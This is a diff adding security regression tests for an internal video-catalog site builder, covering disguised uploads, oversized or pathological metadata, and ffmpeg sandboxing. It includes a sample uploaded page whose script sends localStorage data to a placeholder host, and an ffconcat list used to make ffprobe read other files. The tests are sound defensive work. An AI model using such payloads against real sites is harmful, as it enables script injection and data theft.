@@ -3,13 +3,17 @@
 import contextlib
 import io
 import json
+import os
 import re
 import shutil
+import subprocess
 import sys
 import tempfile
 import threading
+import time
 import unittest
 from pathlib import Path
+from unittest import mock
 
 ROOT = Path(__file__).resolve().parent.parent
 sys.path.insert(0, str(ROOT / "builder"))
@@ -17,7 +21,12 @@ sys.path.insert(0, str(ROOT / "tools"))
 
 import build_catalog  # noqa: E402
 import mock_gitlab  # noqa: E402
-from oetube import site  # noqa: E402
+from oetube import site, thumbs  # noqa: E402
+
+JPEG = (ROOT / "mock" / "videos" / "rag" / "rag-over-a-messy-wiki.jpg").read_bytes()
+PNG = b"\x89PNG\r\n\x1a\n" + b"\x00" * 32  # the signature is all the check reads
+# What an uploader might try to publish as a web page on the site's own address.
+PAGE = "<!doctype html><script>/* oetube-uploaded-page */ fetch('//x.invalid/' + localStorage.length)</script>"
 
 
 def run_build(argv, env=None):
@@ -185,7 +194,8 @@ class Settings(BuildCase):
         videos = {video["id"]: video for video in json.loads((self.out / "catalog.json").read_text("utf-8"))["videos"]}
         transcript = videos["gl:agents/2026-11-24_triage-agent-tool-use.webm"]["transcript"]
         self.assertEqual(transcript["type"], "file")
-        self.assertIn("So here is the tool loop", (self.out / transcript["url"]).read_text("utf-8"))
+        self.assertTrue(transcript["url"].endswith(".json"))
+        self.assertIn("So here is the tool loop", json.loads((self.out / transcript["url"]).read_text("utf-8"))["text"])
         self.assertEqual(videos["gl:agents/2026-11-24_triage-agent-tool-use.webm"]["media"]["type"], "gitlab")
         self.assertEqual(len(list((self.out / "transcripts").iterdir())), 3)
 
@@ -302,16 +312,22 @@ class ConfluenceOverHttp(BuildCase):
 
     def setUp(self):
         super().setUp()
+        self.servers = []
+        self.server, self.base = self.start_server(ROOT / "mock" / "confluence")
+
+    def start_server(self, confluence_dir):
         options = mock_gitlab.parse_args([
-            "--port", "0", "--confluence", str(ROOT / "mock" / "confluence"), "--confluence-token", self.TOKEN,
+            "--port", "0", "--confluence", str(confluence_dir), "--confluence-token", self.TOKEN,
         ])
-        self.server = mock_gitlab.make_server(options)
-        threading.Thread(target=self.server.serve_forever, daemon=True).start()
-        self.base = "http://127.0.0.1:%d/confluence" % self.server.server_address[1]
+        server = mock_gitlab.make_server(options)
+        threading.Thread(target=server.serve_forever, daemon=True).start()
+        self.servers.append(server)
+        return server, "http://127.0.0.1:%d/confluence" % server.server_address[1]
 
     def tearDown(self):
-        self.server.shutdown()
-        self.server.server_close()
+        for server in self.servers:
+            server.shutdown()
+            server.server_close()
         super().tearDown()
 
     def build(self, **changes):
@@ -338,6 +354,187 @@ class ConfluenceOverHttp(BuildCase):
         code, _, err = self.build(OETUBE_CONFLUENCE_TOKEN="wrong-token-0123456789", OETUBE_CONFLUENCE_REQUIRED="1")
         self.assertEqual(code, 1)
         self.assertIn("HTTP 401", err)
+
+    def test_attachment_that_is_not_an_image_is_not_published(self):
+        fixture = self.tmp / "confluence"
+        shutil.copytree(str(ROOT / "mock" / "confluence"), str(fixture))
+        (fixture / "files" / "ai-guild-quarterly-update.jpg").write_text(PAGE, "utf-8")
+        _, base = self.start_server(fixture)
+        code, out, err = self.build(OETUBE_CONFLUENCE_URL=base)
+        self.assertEqual(code, 0, err)
+        self.assertIn("ai-guild-quarterly-update.jpg: thumbnail is not a JPEG, PNG, WebP or GIF image; skipped", out)
+        videos = json.loads((self.out / "catalog.json").read_text("utf-8"))["videos"]
+        self.assertEqual(sum(1 for video in videos if video["thumb"]), 1)
+        assert_site_holds_no_upload(self, self.out)
+
+
+def assert_site_holds_no_upload(case, out_dir, text_in_json=False):
+    """Every thumbnail is a real image named for its type, and the uploaded page is nowhere.
+
+    With text_in_json, the page may be there as text inside a JSON file (a
+    transcript), which no server takes for a web page.
+    """
+    folder = out_dir / "thumbs"
+    for path in folder.iterdir() if folder.is_dir() else ():
+        case.assertEqual(thumbs.image_type(path.read_bytes()), path.suffix, path.name)
+    for path in out_dir.rglob("*"):
+        if path.is_file() and b"oetube-uploaded-page" in path.read_bytes():
+            case.assertTrue(text_in_json, str(path))
+            case.assertEqual(path.suffix, ".json", str(path))
+            case.assertIsInstance(json.loads(path.read_text("utf-8")), dict, str(path))
+
+
+class UploadedFiles(BuildCase):
+    """What people who can upload to the videos project can get into the site."""
+
+    ENV = {
+        "OETUBE_GITLAB_URL": "https://gitlab.corp.example",
+        "OETUBE_VIDEOS_PROJECT": "ai/videos",
+        "OETUBE_OAUTH_APP_ID": "0123456789abcdef",
+    }
+
+    def build_from(self, files, *extra):
+        videos_dir = self.tmp / "videos"
+        for name, data in files.items():
+            path = videos_dir / name
+            path.parent.mkdir(parents=True, exist_ok=True)
+            path.write_bytes(data if isinstance(data, bytes) else data.encode("utf-8"))
+        code, out, err = run_build(self.args("--videos-dir", str(videos_dir), *extra), self.ENV)
+        self.assertEqual(code, 0, err)
+        catalog = json.loads((self.out / "catalog.json").read_text("utf-8"))
+        return {video["id"]: video for video in catalog["videos"]}, out
+
+    def test_only_real_images_become_thumbnails(self):
+        videos, out = self.build_from({
+            "named-page.mp4": b"v", "named-page.md": "---\nthumbnail: page.html\n---\n", "page.html": PAGE,
+            "named-svg.mp4": b"v", "named-svg.md": "---\nthumbnail: /art/cover.svg\n---\n", "art/cover.svg": PAGE,
+            "disguised.mp4": b"v", "disguised.png": PAGE,
+            "renamed.mp4": b"v", "renamed.md": "---\nthumbnail: covers/renamed.jpg\n---\n", "covers/renamed.jpg": PNG,
+            "real.mp4": b"v", "real.jpg": JPEG,
+        })
+        self.assertIn("thumbnail 'page.html' is not a .jpg, .jpeg, .png, .webp or .gif file; ignored", out)
+        self.assertIn("thumbnail '/art/cover.svg' is not a .jpg, .jpeg, .png, .webp or .gif file; ignored", out)
+        self.assertIn("disguised.png: thumbnail is not a JPEG, PNG, WebP or GIF image; skipped", out)
+        for video_id in ("gl:named-page.mp4", "gl:named-svg.mp4", "gl:disguised.mp4"):
+            self.assertIsNone(videos[video_id]["thumb"], video_id)
+        # Named for what the file is, not for what it was called.
+        self.assertTrue(videos["gl:renamed.mp4"]["thumb"].endswith(".png"))
+        self.assertTrue(videos["gl:real.mp4"]["thumb"].endswith(".jpg"))
+        self.assertEqual(len(list((self.out / "thumbs").iterdir())), 2)
+        assert_site_holds_no_upload(self, self.out)
+
+    def test_oversized_details_files_and_descriptions(self):
+        videos, out = self.build_from({
+            "huge.mp4": b"v", "huge.md": "---\ntitle: Never read\n---\n" + "x" * (1024 * 1024),
+            "long.mp4": b"v", "long.md": "---\ntitle: Long\n---\n" + "word " * 20000,
+        })
+        self.assertIn("huge.md: the details file is over 1 MB; ignored", out)
+        self.assertEqual(videos["gl:huge.mp4"]["title"], "Huge")
+        self.assertIn("long.mp4: the description is over 50000 characters; cut short", out)
+        self.assertEqual(videos["gl:long.mp4"]["title"], "Long")
+        self.assertLessEqual(len(videos["gl:long.mp4"]["description"]), 50001)
+
+    def test_transcripts_and_copied_videos_are_never_served_as_pages(self):
+        # A server that does not know ".md" (or ".mp4") guesses the type from
+        # the first bytes, so these would have been served as pages.
+        webm = (ROOT / "mock" / "videos" / "rag" / "rag-over-a-messy-wiki.webm").read_bytes()
+        videos, out = self.build_from({
+            "talk.webm": webm, "talk.transcript.md": PAGE,
+            "page.mp4": "\n  " + PAGE,
+        }, "--bake-media")
+        self.assertIn("page.mp4: the video file looks like a web page, not a video; left out", out)
+        self.assertNotIn("gl:page.mp4", videos)
+        talk = videos["gl:talk.webm"]
+        self.assertTrue(talk["media"]["url"].endswith(".webm"))
+        self.assertTrue(talk["transcript"]["url"].endswith(".json"))
+        published = (self.out / talk["transcript"]["url"]).read_text("utf-8")
+        self.assertTrue(published.startswith("{"))
+        self.assertEqual(json.loads(published), {"text": PAGE})
+        assert_site_holds_no_upload(self, self.out, text_in_json=True)
+
+    def test_hostile_details_files_neither_stall_nor_stop_the_build(self):
+        pointer = b"version https://git-lfs.github.com/spec/v1\noid sha256:" + b"0" * 64 + "\nsize \u00b2\n".encode("utf-8")
+        start = time.monotonic()
+        videos, out = self.build_from({
+            "quotes.mp4": b"v", "quotes.md": "---\ntags: a" + "'" * 200000 + "\n---\n",
+            "nines.mp4": b"v", "nines.md": "---\nduration: " + "9" * 400 + "\n---\n",
+            "digits.mp4": b"v", "digits.md": "---\nduration: 1:" + "9" * 5000 + "\n---\n",
+            "pointer.mp4": pointer,
+        })
+        self.assertLess(time.monotonic() - start, 10)
+        self.assertEqual(len(videos["gl:quotes.mp4"]["tags"]), 1)
+        self.assertIsNone(videos["gl:nines.mp4"]["duration"])
+        self.assertIsNone(videos["gl:digits.mp4"]["duration"])
+        self.assertIn("gl:pointer.mp4", videos)
+
+    def test_copied_videos_keep_a_video_extension(self):
+        self.assertEqual(build_catalog._media_ext(Path("talk.WEBM"), "video/webm"), ".webm")
+        self.assertEqual(build_catalog._media_ext(Path("page.html"), "video/mp4"), ".mp4")
+        self.assertEqual(build_catalog._media_ext(Path("page.html"), "text/html"), ".bin")
+
+
+class FfmpegIsFenced(unittest.TestCase):
+    """ffmpeg reads files chosen by uploaders: only local video files, and without the build's tokens."""
+
+    def setUp(self):
+        self._tmp = tempfile.TemporaryDirectory(prefix="oetube-test-")
+        self.tmp = Path(self._tmp.name)
+
+    def tearDown(self):
+        self._tmp.cleanup()
+
+    def test_commands_carry_the_limits_and_no_tokens(self):
+        calls = []
+
+        def fake_run(args, **kwargs):
+            calls.append((args, kwargs.get("env")))
+            return subprocess.CompletedProcess(args, 1, b"", b"")
+
+        secrets = {"OETUBE_CONFLUENCE_TOKEN": "secret-value-1", "OETUBE_VIDEOS_TOKEN": "secret-value-2", "CI_JOB_TOKEN": "secret-value-3"}
+        with mock.patch.object(thumbs.subprocess, "run", fake_run), mock.patch.dict(os.environ, secrets):
+            thumbs.probe_duration(Path("in.mp4"))
+            thumbs.grab_frame(Path("in.mp4"), self.tmp / "out.jpg", 10)
+        self.assertEqual([args[0] for args, _ in calls], ["ffprobe", "ffmpeg"])
+        for args, env in calls:
+            self.assertIsNotNone(env)
+            self.assertTrue(set(env) <= set(thumbs.FFMPEG_ENV_KEYS), sorted(env))
+            self.assertNotIn("secret-value", repr(env))
+            source = args.index("in.mp4")
+            self.assertEqual(args[args.index("-protocol_whitelist") + 1], "file")
+            self.assertIn("matroska", args[args.index("-format_whitelist") + 1])
+            self.assertLess(args.index("-protocol_whitelist"), source)
+            self.assertLess(args.index("-format_whitelist"), source)
+
+    def test_odd_probe_output_is_not_a_duration(self):
+        for output in (b"inf\n", b"nan\n", b"-5\n", b"N/A\n", b"", b"12.6\n"):
+            def fake_run(args, output=output, **kwargs):
+                return subprocess.CompletedProcess(args, 0, output, b"")
+
+            with mock.patch.object(thumbs.subprocess, "run", fake_run):
+                self.assertEqual(thumbs.probe_duration(Path("in.mp4")), 13 if output == b"12.6\n" else None, output)
+
+    @unittest.skipUnless(thumbs.ffmpeg_available(), "ffmpeg is not installed")
+    def test_videos_work_and_other_formats_are_refused(self):
+        source = ROOT / "mock" / "videos" / "rag" / "rag-over-a-messy-wiki.webm"
+        duration = thumbs.probe_duration(source)
+        self.assertTrue(duration and duration > 0)
+        frame = self.tmp / "frame.jpg"
+        self.assertTrue(thumbs.grab_frame(source, frame, duration))
+        self.assertEqual(thumbs.image_type(frame.read_bytes()), ".jpg")
+        # A concat list dressed up as a video would make ffmpeg read other files.
+        shutil.copyfile(str(source), str(self.tmp / "part.webm"))
+        listing = self.tmp / "list.mp4"
+        listing.write_text("ffconcat version 1.0\nfile part.webm\nduration 5\n", "utf-8")
+        # Without the limits, ffprobe follows the list (and would read any file it names) ...
+        command = thumbs.probe_command(listing)
+        for option in ("-protocol_whitelist", "-format_whitelist"):
+            at = command.index(option)
+            del command[at:at + 2]
+        plain = subprocess.run(command, stdout=subprocess.PIPE, stderr=subprocess.PIPE, check=False, timeout=60)
+        self.assertEqual(plain.stdout.decode().strip(), "5.000000")
+        # ... with them, it does not.
+        self.assertIsNone(thumbs.probe_duration(listing))
+        self.assertFalse(thumbs.grab_frame(listing, self.tmp / "other.jpg", 2))
 
 
 if __name__ == "__main__":
